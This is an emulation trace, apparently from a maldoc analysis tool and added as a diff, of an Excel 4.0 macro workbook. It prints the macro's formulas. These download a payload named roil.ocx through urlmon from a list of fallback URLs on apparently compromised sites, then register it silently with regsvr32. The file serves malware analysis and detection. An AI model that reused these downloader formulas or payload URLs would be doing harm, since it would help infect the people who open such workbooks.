@@ -1,0 +1,24 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: HUNJK!E1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: HUNJK!E1
+XLM:E11                                          , FullEvaluation    , FORMULA("CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://landingpageis.com/alfacgiapi/IhZmV1LIJwi6O/"",""..\roil.ocx"",0,0)",E15)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://landingpageis.com/alfacgiapi/IhZmV1LIJwi6O/","..\roil.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO1<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://londoninsurancelife-lmg.com/wp-content/HukqubgSP/"",""..\roil.ocx"",0,0))",E17)
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO2<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://franciscosobrado.com/wp-content/xp/"",""..\roil.ocx"",0,0))",E19)
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO3<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://britainsolicitors.com/wp-admin/disNolZkYooJTascNDEk/"",""..\roil.ocx"",0,0))",E21)
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO4<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://w""&""ww.curtisse.com/wordpress/kXUx9P38X/"",""..\roil.ocx"",0,0))",E23)
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO5<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://bsprabodhini.org/wp-content/i1e8aSEloGChNad3m/"",""..\roil.ocx"",0,0))",E25)
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO6<0, CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://toyota-4wd.com/wp-content/55d3MMJGg6CMSFhS/"",""..\roil.ocx"",0,0))",E27)
+XLM:E11                                          , FullEvaluation    , FORMULA("IF(MFCO7<0, CLOSE(0),)",E29)
+XLM:E11                                          , FullEvaluation    , FORMULA("EXEC(""C:\Windows\SysWow64\regsvr32.exe -s ..\roil.ocx"")",E29)
+XLM:E11                                          , FullEvaluation    , FORMULA("RETURN()",E35)
+XLM:E11                                          , FullEvaluation    , true
+XLM:E15                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://landingpageis.com/alfacgiapi/IhZmV1LIJwi6O/","..\roil.ocx",0,0)
+XLM:E17                                          , FullEvaluation    , IF(MFCO1<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://londoninsurancelife-lmg.com/wp-content/HukqubgSP/","..\roil.ocx",0,0))
+XLM:E19                                          , FullEvaluation    , IF(MFCO2<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://franciscosobrado.com/wp-content/xp/","..\roil.ocx",0,0))
+XLM:E21                                          , FullEvaluation    , IF(MFCO3<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://britainsolicitors.com/wp-admin/disNolZkYooJTascNDEk/","..\roil.ocx",0,0))
+XLM:E23                                          , FullEvaluation    , IF(MFCO4<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://w"&"ww.curtisse.com/wordpress/kXUx9P38X/","..\roil.ocx",0,0))
+XLM:E25                                          , FullEvaluation    , IF(MFCO5<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://bsprabodhini.org/wp-content/i1e8aSEloGChNad3m/","..\roil.ocx",0,0))
+XLM:E27                                          , FullEvaluation    , IF(MFCO6<0,CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://toyota-4wd.com/wp-content/55d3MMJGg6CMSFhS/","..\roil.ocx",0,0))
+XLM:E29                                          , HostAction        , EXEC("C:\Windows\SysWow64\regsvr32.exe -s ..\roil.ocx")
+XLM:E35                                          , FullEvaluation    , RETURN()
